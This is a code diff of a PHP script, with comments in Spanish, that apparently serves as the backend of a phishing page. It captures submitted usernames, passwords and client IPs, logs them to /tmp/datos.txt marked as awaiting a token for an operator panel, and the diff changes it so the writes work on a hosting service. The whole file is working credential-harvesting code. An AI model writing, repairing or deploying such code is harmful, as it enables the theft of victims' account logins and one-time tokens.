@@ -1,5 +1,7 @@
 <?php
 session_start();
+ini_set('display_errors', 1);
+error_reporting(E_ALL);
 
 if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     $usuario = isset($_POST['usr']) ? $_POST['usr'] : 'No capturado';
@@ -17,12 +19,19 @@ if ($_SERVER['REQUEST_METHOD'] === 'POST') {
     $_SESSION['clave'] = $clave;
     $_SESSION['ip'] = $ip_cliente;
 
-    // Crear el registro incluyendo la IP real para que aparezca en el panel de inmediato
+    // Crear el registro incluyendo la IP real
     $registro = "Fecha: " . date("Y-m-d H:i:s") . " | IP: " . $ip_cliente . " | Usuario/Cuenta: " . $usuario . " | Clave: " . $clave . " | Estado: Pendiente de Token\n";
 
-    // Guardar en el archivo de texto
-    @file_put_contents("/tmp/datos.txt", $registro, FILE_APPEND);
-    @file_put_contents("datos.txt", $registro, FILE_APPEND);
+    // Usar la ruta absoluta de /tmp para garantizar escritura en Render
+    $ruta_archivo = "/tmp/datos.txt";
+    
+    $resultado = file_put_contents($ruta_archivo, $registro, FILE_APPEND);
+
+    if ($resultado === false) {
+        http_response_code(500);
+        echo "Error al escribir el archivo";
+        exit();
+    }
 
     echo "OK";
     exit();
